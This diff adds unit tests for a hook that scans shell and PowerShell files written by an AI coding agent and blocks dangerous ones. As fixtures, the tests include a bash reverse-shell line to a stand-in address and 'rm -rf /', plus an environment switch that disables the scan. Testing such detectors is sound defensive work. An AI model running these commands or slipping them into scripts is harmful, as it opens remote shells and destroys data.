@@ -132,6 +132,88 @@ class EditHookFindsPython(unittest.TestCase):
         self.assertEqual(done.returncode, 0, done.stderr)
 
 
+@unittest.skipIf(os.name == "nt", "stand-in tools are POSIX shell scripts")
+class EditHookScansScripts(unittest.TestCase):
+    """The PostToolUse hook runs hooks/script_scan.py on shell and PowerShell edits."""
+
+    def setUp(self) -> None:
+        self.tmp = Path(tempfile.mkdtemp())
+        self.project = self.tmp / "project"
+        self.bin = self.tmp / "bin"
+        self.project.mkdir()
+        self.bin.mkdir()
+
+    def tearDown(self) -> None:
+        shutil.rmtree(self.tmp, ignore_errors=True)
+
+    def run_edit(
+        self, name: str, text: str, **env: str
+    ) -> subprocess.CompletedProcess[str]:
+        (self.project / name).write_text(text, encoding="utf-8")
+        payload = {
+            "session_id": "test",
+            "hook_event_name": "PostToolUse",
+            "tool_name": "Write",
+            "tool_input": {"file_path": name},
+            "cwd": str(self.project),
+        }
+        base = {
+            "PATH": str(self.bin),
+            "CLAUDE_PROJECT_DIR": str(self.project),
+            "CLAUDE_PLUGIN_DATA": str(self.tmp / "data"),
+        }
+        return subprocess.run(
+            [sys.executable, str(GATE), "edit"],
+            input=json.dumps(payload),
+            capture_output=True,
+            text=True,
+            env={**base, **env},
+            check=False,
+        )
+
+    def test_a_critical_finding_exits_2_naming_the_rule(self) -> None:
+        done = self.run_edit("deploy.sh", "bash -i >& /dev/tcp/192.0.2.1/4444 0>&1\n")
+        self.assertEqual(done.returncode, 2)
+        path = self.project / "deploy.sh"
+        self.assertIn(f"script scan found dangerous code in {path}.", done.stderr)
+        self.assertIn(f"{path}:1: SH006 critical:", done.stderr)
+        self.assertIn("allow[<id>]", done.stderr)
+
+    def test_a_safe_script_exits_0_with_no_output(self) -> None:
+        done = self.run_edit("build.ps1", "uv sync\nuv run pytest -q\n")
+        self.assertEqual((done.returncode, done.stdout, done.stderr), (0, "", ""))
+
+    def test_a_medium_finding_is_context_not_a_block(self) -> None:
+        done = self.run_edit("setup.sh", "sudo apt-get install -y jq\n")
+        self.assertEqual(done.returncode, 0, done.stderr)
+        context = json.loads(done.stdout)["hookSpecificOutput"]["additionalContext"]
+        self.assertIn("setup.sh:1: SH012 medium:", context)
+
+    def test_linter_warnings_ride_along_with_a_finding(self) -> None:
+        fake_tool(
+            self.bin,
+            "shellcheck",
+            "deploy.sh:1:1: warning: Quote this to prevent word splitting. [SC2086]",
+            1,
+        )
+        done = self.run_edit("deploy.sh", "rm -rf /\n")
+        self.assertEqual(done.returncode, 2)
+        self.assertIn("SC2086", done.stderr)
+
+    def test_the_switch_turns_the_scan_off(self) -> None:
+        done = self.run_edit(
+            "deploy.sh", "rm -rf /\n", PYTHON_DEV_TOOLKIT_SKIPS_SCRIPT_SCAN="true"
+        )
+        self.assertEqual((done.returncode, done.stdout, done.stderr), (0, "", ""))
+
+    def test_hooks_is_on_false_does_not_turn_the_scan_off(self) -> None:
+        done = self.run_edit(
+            "deploy.sh", "rm -rf /\n", PYTHON_DEV_TOOLKIT_HOOKS_IS_ON="false"
+        )
+        self.assertEqual(done.returncode, 2)
+        self.assertIn("SH002 critical", done.stderr)
+
+
 class TestsFor(unittest.TestCase):
     """Which test files the edit hook runs for a module (pure function, so it runs on Windows too)."""
 
